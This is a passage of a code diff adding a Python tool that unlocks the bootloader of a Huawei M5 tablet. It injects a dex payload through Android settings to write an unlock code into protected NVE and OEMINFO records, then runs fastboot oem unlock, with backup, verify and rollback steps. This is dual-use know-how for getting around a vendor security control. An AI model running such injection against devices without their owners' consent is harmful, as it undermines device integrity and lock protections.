+    last_boot = last_file.read_text(encoding="utf-8", errors="replace").strip() if last_file.exists() else ""
+    if cur_boot and (cur_boot == b_boot or cur_boot == last_boot):
+        die("本次开机已经用过注入机会（备份或上一次注入）。"
+            f"请先重启设备：{os.path.basename(get_adb())} -s {ADB_SERIAL} reboot，开机后再运行 apply。")
+
+    print()
+    print("================ 写入前确认 ================")
+    print(f"设备          : {HW_SERIAL} ({prop('ro.product.model')} / {prop('ro.build.display.id')})")
+    print(f"解锁码        : {code}")
+    print(f"NVE[315] 目标 : {sha}")
+    print(f"OEMINFO[98]   : 原 sha256={sha98}")
+    print("                将写入 FRP\\0 到前 4 字节，后 508 字节保持原样（512 字节）")
+    if nve_mode == "unreadable":
+        print("NVE[315] 原值 : 不可读（已接受不可恢复）")
+    else:
+        print(f"NVE[315] 原值 : {nve_arg}")
+    print("============================================")
+    print("注意：解锁成功后会清空设备数据；此步骤只改 NVE[315] 与 OEMINFO[98]。")
+    confirm_yes("确认写入请输入大写 YES: ")
+
+    info("开始写入（会消耗本次开机的唯一一次注入机会）...")
+    out = inject_and_collect("write", [sha, sha98, nve_mode, nve_arg], dex_arg=args.dex)
+    if out is None:
+        return 1
+    write_text_lf(DEV_STATE / "apply.out", out, 0o600)
+    print("---- 设备返回 ----")
+    print(out.rstrip())
+    print("------------------")
+    out_lines = [l.strip() for l in out.splitlines()]
+    if "RESULT=OK" not in out_lines:
+        reason = parse_kv(out).get("RESULT", "")
+        err(f"apply 未成功：{reason}")
+        if "partial_nve_written" in out:
+            warn("NVE[315] 已写入目标值，但 OEMINFO[98] 尚未写入。")
+            warn("请重启设备后重新运行 apply；它会识别 NVE 已是目标值并只补写 OEMINFO[98]。")
+        return 1
+    if "NVE315_WRITE=OK" not in out_lines or "OEMINFO98_WRITE=OK" not in out_lines:
+        err("apply 输出缺少写入成功标记，已按失败处理。")
+        return 1
+
+    write_text_lf(DEV_STATE / "apply.ok", "\n".join([
+        f"applied_utc={datetime.now(timezone.utc).strftime('%Y-%m-%dT%H:%M:%SZ')}",
+        f"hw_serial={HW_SERIAL}",
+        f"boot_id={cur_boot}",
+        f"code_sha256={sha}",
+        f"oeminfo98_before_sha256={sha98}",
+        f"nve315_backup_status={nstatus}",
+    ]) + "\n", 0o600)
+    ok("apply 成功：NVE[315] 与 OEMINFO[98] 均已写入并回读校验。")
+    print()
+    info("下一步：unlock（重启到 fastboot 并执行 oem unlock）")
+    print("  python scripts/m5-unlock.py unlock")
+    return 0
+
+
+def cmd_unlock(args):
+    global ADB_SERIAL, HW_SERIAL, STATE_KEY, DEV_STATE
+    adb_online = False
+    if ADB_SERIAL:
+        rc, out, _ = run_cmd([get_adb(), "-s", ADB_SERIAL, "get-state"])
+        adb_online = out.strip() == "device"
+    else:
+        devs = list_adb_devices()
+        if len(devs) == 1:
+            ADB_SERIAL = devs[0]
+            adb_online = True
+        elif len(devs) > 1:
+            die("发现多台 adb 设备，请用 -s <序列号> 指定目标设备。")
+
+    if adb_online:
+        hw = adb_out("shell", "getprop", "ro.serialno")
+        if not hw or ":" in hw:
+            hw = adb_out("shell", "getprop", "ro.boot.serialno")
+        if not hw or ":" in hw:
+            hw = ADB_SERIAL
+        HW_SERIAL = hw
+    elif ADB_SERIAL and ":" not in ADB_SERIAL:
+        HW_SERIAL = ADB_SERIAL
+    else:
+        fdevs = list_fastboot_devices()
+        if len(fdevs) == 1:
+            HW_SERIAL = fdevs[0]
+        elif not fdevs:
+            die("未发现 adb 或 fastboot 设备。")
+        else:
+            die("发现多台 fastboot 设备，请用 -s <序列号> 指定目标设备。")
+    STATE_KEY = sanitize(HW_SERIAL)
+    ensure_state_dirs()
+
+    codefile = DEV_STATE / "code.txt"
+    if not codefile.exists():
+        die("未找到解锁码。请先运行 plan。")
+    if not (DEV_STATE / "apply.ok").exists():
+        die("尚未成功执行 apply。请先完成 apply。")
+    code = kv_get(codefile, "CODE")
+    if len(code) != 16:
+        die("解锁码格式异常。")
+
+    if adb_online:
+        locked = prop("ro.boot.flash.locked")
+        vb = prop("ro.boot.verifiedbootstate")
+        if locked == "0" or vb == "orange":
+            ok(f"设备已经解锁（flash.locked={locked}, verifiedbootstate={vb}），无需再次解锁。")
+            return 0
+        if ":" in ADB_SERIAL:
+            warn(f"当前是无线 adb（{ADB_SERIAL}）。进入 fastboot 后无线连接会断开，请确保已插 USB 数据线；")
+            warn("如果 fastboot 阶段电脑看不到设备，请用 USB 连接后重新运行 unlock。")
+        confirm_yes("即将重启到 bootloader 并执行 oem unlock。解锁会清空数据，屏幕会要求手动确认。输入 YES 继续: ")
+        info("重启到 bootloader ...")
+        rc, _, e = adb("reboot", "bootloader")
+        if rc != 0:
+            die(f"重启到 bootloader 失败：{e.strip()}")
+    else:
+        confirm_yes("即将执行 oem unlock（解锁会清空数据，屏幕会要求手动确认）。输入 YES 继续: ")
+
+    info("等待 fastboot 设备出现（最多 60 秒）...")
+    found = False
+    for _ in range(60):
+        fdevs = list_fastboot_devices()
+        if HW_SERIAL in fdevs:
+            found = True
+            break
+        if not HW_SERIAL and len(fdevs) == 1:
+            HW_SERIAL = fdevs[0]
+            STATE_KEY = sanitize(HW_SERIAL)
+            DEV_STATE = STATE_DIR / STATE_KEY
+            DEV_STATE.mkdir(parents=True, exist_ok=True)
+            found = True
+            break
+        time.sleep(1)
+    if not found:
+        die("未等到 fastboot 设备。请确认设备已进入 bootloader（音量下 + 电源），并检查 fastboot 权限/驱动。")
+
+    rc, out, errout = fb("oem", "lock-state", "info")
+    state_out = (out + errout).strip()
+    print(state_out)
+    if "USER LockState: UNLOCKED" in state_out:
+        ok("设备已经是解锁状态。")
+        return 0
+    if "USER LockState: LOCKED" not in state_out:
+        warn("无法确认锁状态（输出异常）。为避免误操作，已停止；请手动检查后再试。")
+        return 1
+
+    info("执行 fastboot oem unlock ... 请在设备屏幕上确认（音量键/电源键或触屏提示）。")
+    rc, out, errout = fb("oem", "unlock", code)
+    text = (out + errout).strip()
+    print(text)
+    if re.search(r"FAILED|check password failed|Necessary to|not allowed|error", text, re.I):
+        err("fastboot oem unlock 返回失败。")
+        err("不要连续重试：错误次数过多会触发 30 秒重启锁定。请检查 apply 输出与备份后再决定下一步。")
+        return 1
+    if rc != 0:
+        err(f"fastboot 返回非零状态（{rc}）。请检查设备屏幕是否还在等待确认。")
+        return 1
+    ok("oem unlock 已提交。若屏幕出现确认框，请点“继续”；设备随后会清空数据并重启。")
+    info("等待目标设备重新出现（最多 180 秒）...")
+    seen = False
+    for _ in range(180):
+        ad = list_adb_devices()
+        fd = list_fastboot_devices()
+        if HW_SERIAL in ad or (ADB_SERIAL and ADB_SERIAL in ad) or HW_SERIAL in fd:
+            seen = True
+            break
+        time.sleep(1)
+    if seen:
+        info("设备已重新出现。首次开机可能需要几分钟；开机后运行 verify 验证。")
+    else:
+        warn("等待超时。设备可能仍在清空数据/首次开机；稍后连接后运行 verify。")
+    return 0
+
+
+def cmd_verify(args):
+    global ADB_SERIAL, HW_SERIAL, STATE_KEY
+    devs = list_adb_devices()
+    adb_online = False
+    if ADB_SERIAL:
+        rc, out, _ = run_cmd([get_adb(), "-s", ADB_SERIAL, "get-state"])
+        adb_online = out.strip() == "device"
+    elif len(devs) == 1:
+        ADB_SERIAL = devs[0]
+        adb_online = True
+
+    if adb_online:
+        locked = prop("ro.boot.flash.locked")
+        vb = prop("ro.boot.verifiedbootstate")
+        print(f"flash.locked={locked}")
+        print(f"verifiedbootstate={vb}")
+        if locked == "0" and vb == "orange":
+            ok("解锁验证通过：bootloader 已解锁（verifiedbootstate=orange, flash.locked=0）。")
+            return 0
+        err(f"尚未解锁（flash.locked={locked}, verifiedbootstate={vb}）。")
+        return 1
+
+    fdevs = list_fastboot_devices()
+    if HW_SERIAL and HW_SERIAL in fdevs:
+        pass
+    elif ADB_SERIAL and ":" not in ADB_SERIAL and ADB_SERIAL in fdevs:
+        HW_SERIAL = ADB_SERIAL
+        STATE_KEY = sanitize(HW_SERIAL)
+    elif len(fdevs) == 1:
+        HW_SERIAL = fdevs[0]
+        STATE_KEY = sanitize(HW_SERIAL)
+    elif not fdevs:
+        die("未发现 adb 或 fastboot 设备。")
+    else:
+        die("发现多台 fastboot 设备，请用 -s <序列号> 指定目标设备。")
+
+    rc, out, errout = fb("oem", "lock-state", "info")
+    state_out = (out + errout).strip()
+    print(state_out)
+    if "USER LockState: UNLOCKED" in state_out:
+        ok("解锁验证通过：USER LockState: UNLOCKED。")
+        return 0
+    err("尚未解锁。")
+    return 1
+
+
+def cmd_rollback98(args):
+    resolve_adb_device()
+    ensure_state_dirs()
+    locked = prop("ro.boot.flash.locked")
+    vb = prop("ro.boot.verifiedbootstate")
+    if locked == "0" or vb == "orange":
+        warn("设备已经解锁，通常无需恢复 OEMINFO[98]。已中止。")
+        return 2
+    bdir = latest_backup_dir()
+    if not bdir:
+        die("未找到备份。")
+    bin98 = bdir / "oeminfo98.bin"
+    if not bin98.is_file() or bin98.stat().st_size != 512:
+        die("备份中缺少 oeminfo98.bin。")
+    sha98 = kv_get(bdir / "manifest.txt", "oeminfo98_sha256")
+    hex98 = bin98.read_bytes().hex()
+    if len(hex98) != 1024:
+        die("oeminfo98.bin 长度异常。")
+    b_boot = kv_get(bdir / "manifest.txt", "boot_id")
+    cur_boot = adb_out("shell", "cat", "/proc/sys/kernel/random/boot_id")
+    last_file = DEV_STATE / "last_inject_boot_id"
+    last_boot = last_file.read_text(encoding="utf-8", errors="replace").strip() if last_file.exists() else ""
+    if cur_boot and (cur_boot == b_boot or cur_boot == last_boot):
+        die("本次开机已经用过注入机会。请先重启设备，开机后再运行 rollback98。")
+    confirm_yes(f"将把 OEMINFO[98] 恢复为备份原值（sha256={sha98}）。输入 YES 继续: ")
+    out = inject_and_collect("write98", [hex98], dex_arg=args.dex)
+    if out is None:
+        return 1
+    print(out.rstrip())
+    lines = [l.strip() for l in out.splitlines()]
+    if "RESULT=OK" not in lines:
+        err("恢复 OEMINFO[98] 失败。")
+        return 1
+    after = parse_kv(out).get("OEMINFO98_AFTER_SHA256", "")
+    if after != sha98:
+        err(f"回读校验不一致（{after} != {sha98}）。")
+        return 1
+    try:
+        (DEV_STATE / "apply.ok").unlink()
+    except OSError:
+        pass
+    ok("OEMINFO[98] 已恢复为备份原值。已清除 apply.ok；保留 code.txt 以便重新 apply。")
+    return 0
+
+
+def cmd_clean_settings(args):
+    resolve_adb_device()
+    if clean_settings_host():
+        ok("hidden_api_blacklist_exemptions 已清理并校验为 null/空。")
+        return 0
+    err("清理失败。请在重启前手动执行：")
+    err(f"  {os.path.basename(get_adb())} -s {ADB_SERIAL} shell settings delete global hidden_api_blacklist_exemptions")
+    err(f"  {os.path.basename(get_adb())} -s {ADB_SERIAL} shell settings get global hidden_api_blacklist_exemptions")
+    err("并参考 docs/RECOVERY.md。")
+    return 1
+
+
+def print_state_summary():
+    bdir = latest_backup_dir()
+    if bdir:
+        print(f"backup        : {bdir.name}  ({kv_get(bdir / 'manifest.txt', 'created_utc')})")
+        print(f"  oeminfo98   : sha256={kv_get(bdir / 'manifest.txt', 'oeminfo98_sha256')}")
+        print(f"  nve315      : {kv_get(bdir / 'manifest.txt', 'nve315_status')}")
+    else:
+        print("backup        : 无")
+    codefile = DEV_STATE / "code.txt"
+    if codefile.exists():
+        sha = kv_get(codefile, "SHA256")
+        print(f"code          : 已生成 (sha256={sha[:12]}...)")
+    else:
+        print("code          : 无")
+    applyok = DEV_STATE / "apply.ok"
+    if applyok.exists():
+        first = applyok.read_text(encoding="utf-8", errors="replace").splitlines()
+        print(f"apply         : {first[0] if first else ''}")
+    else:
+        print("apply         : 未执行")
+
+
+def cmd_status(args):
+    global DEV_STATE, ADB_SERIAL
+    devs = list_adb_devices()
+    adb_online = False
+    if ADB_SERIAL:
+        rc, out, _ = run_cmd([get_adb(), "-s", ADB_SERIAL, "get-state"])
+        adb_online = out.strip() == "device"
+    elif len(devs) == 1:
+        ADB_SERIAL = devs[0]
+        adb_online = True
+
+    if adb_online:
+        resolve_adb_device()
+        ensure_state_dirs()
+        print(f"设备：{HW_SERIAL} (adb: {ADB_SERIAL})")
+        print_state_summary()
+        return 0
+
+    info("当前没有唯一可用的 adb 设备；仅显示本地状态。")
+    if STATE_DIR and STATE_DIR.is_dir():
+        found = False
+        for d in sorted(STATE_DIR.iterdir()):
+            if d.is_dir():
+                found = True
+                DEV_STATE = d
+                print(f"== {DEV_STATE} ==")
+                print_state_summary()
+        if not found:
+            print(f"尚无本地状态目录：{STATE_DIR}")
+    else:
+        print(f"尚无本地状态目录：{STATE_DIR}")
+    return 0
+
+
+# -------------------------------------------------------------------- CLI
+
+def build_parser():
+    p = argparse.ArgumentParser(
+        prog="m5-unlock.py",
+        description="M5 Unlock — 华为平板 M5（麒麟 960）免拆机 Bootloader 解锁工具（Windows/Linux/macOS 纯 Python 主控）",
+        formatter_class=argparse.RawDescriptionHelpFormatter,
+        epilog=(
+            "典型流程:\n"
+            "  1) python scripts/m5-unlock.py preflight\n"
+            "  2) python scripts/m5-unlock.py backup\n"
+            "  3) adb -s <设备> reboot\n"
+            "  4) python scripts/m5-unlock.py plan\n"
+            "  5) python scripts/m5-unlock.py apply\n"
+            "  6) python scripts/m5-unlock.py unlock\n"
+            "  7) python scripts/m5-unlock.py verify\n\n"
+            "注意: 本工具要求设备已退出华为账号并关闭“查找设备”（OEMINFO 95 == 0）。\n"
+            "      它不包含任何绕过账号锁/激活锁的功能。解锁会清空设备数据。"
+        ),
+    )
+    p.add_argument("command", nargs="?", choices=[
+        "preflight", "backup", "plan", "apply", "unlock", "verify",
+        "rollback98", "clean-settings", "status",
+    ], help="要执行的子命令")
+    p.add_argument("-s", "--serial", dest="serial",
+                   help="指定 adb/fastboot 设备序列号（多设备时必须）")
+    p.add_argument("-y", "--yes", action="store_true", help="非交互确认（跳过输入 YES）")
+    p.add_argument("--state-dir", help="本地状态/备份目录（默认见文档）")
+    p.add_argument("--dex", help="指定设备端 dex 文件（默认 prebuilt/m5unlock.dex 或 build/m5unlock.dex）")
+    p.add_argument("--allow-untested", action="store_true",
+                   help="允许对未实测的麒麟 960 机型运行 backup")
+    p.add_argument("--allow-untested-write", action="store_true",
+                   help="允许对未实测的麒麟 960 机型运行 apply（高风险）")
+    p.add_argument("--accept-nve-unrecoverable", action="store_true",
+                   help="接受 NVE[315] 原值为非 UTF-8、无法备份/恢复")
+    return p
+
+
+def main(argv=None):
+    global ADB_BIN, FB_BIN, ADB_SERIAL, STATE_DIR, TMP_DIR
+    global ASSUME_YES, ALLOW_UNTESTED, ALLOW_UNTESTED_WRITE, ACCEPT_NVE_UNRECOVERABLE
+    parser = build_parser()
+    args = parser.parse_args(argv)
+    if not args.command:
+        parser.print_help()
+        return 0
+
+    ADB_BIN = os.environ.get("ADB") or shutil.which("adb")
+    FB_BIN = os.environ.get("FASTBOOT") or shutil.which("fastboot")
+    ADB_SERIAL = args.serial
+    ASSUME_YES = args.yes
+    ALLOW_UNTESTED = args.allow_untested or args.allow_untested_write
+    ALLOW_UNTESTED_WRITE = args.allow_untested_write
+    ACCEPT_NVE_UNRECOVERABLE = args.accept_nve_unrecoverable
+    if args.state_dir:
+        STATE_DIR = Path(args.state_dir).expanduser()
+    else:
+        env_state = os.environ.get("M5_STATE_DIR") or os.environ.get("STATE_DIR")
+        STATE_DIR = Path(env_state or default_state_dir()).expanduser()
+
+    TMP_DIR = tempfile.mkdtemp(prefix="m5unlock_")
+    try:
+        dispatch = {
+            "preflight": cmd_preflight,
+            "backup": cmd_backup,
+            "plan": cmd_plan,
+            "apply": cmd_apply,
+            "unlock": cmd_unlock,
+            "verify": cmd_verify,
+            "rollback98": cmd_rollback98,
+            "clean-settings": cmd_clean_settings,
+            "status": cmd_status,
+        }
+        return dispatch[args.command](args)
+    except KeyboardInterrupt:
+        err("已中断。")
+        return 130
+    finally:
+        shutil.rmtree(TMP_DIR, ignore_errors=True)
+
+
+if __name__ == "__main__":
+    sys.exit(main())
